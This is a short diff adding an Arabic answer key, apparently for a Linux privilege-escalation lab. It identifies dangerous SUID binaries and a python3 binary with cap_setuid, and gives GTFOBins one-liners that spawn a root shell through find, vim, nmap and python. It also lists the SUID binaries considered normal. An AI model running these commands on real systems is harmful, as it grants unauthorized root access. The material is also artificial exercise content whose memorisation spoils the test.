@@ -1,0 +1,8 @@
+الإجابات:
+
+الثالوث الخطير (كلهم في GTFOBins ويطلعوك root):
+1) /usr/bin/find - SUID: find . -exec /bin/sh -p \; -quit
+2) /usr/bin/vim.basic - SUID: vim -c ':!/bin/sh'
+3) /usr/bin/nmap - النسخ القديمة فيها mode تفاعلي: nmap --interactive ثم !sh
+وكمان /usr/bin/python3.11 عليه cap_setuid - يعني أي يوزر يقدر يعمل: python3 -c 'import os; os.setuid(0); os.system("/bin/sh")'
+الطبيعي يفضل: sudo, su, passwd, mount, umount, chsh, chfn, newgrp, gpasswd, pkexec, dbus helper, ping/mtr/tcpdump caps.
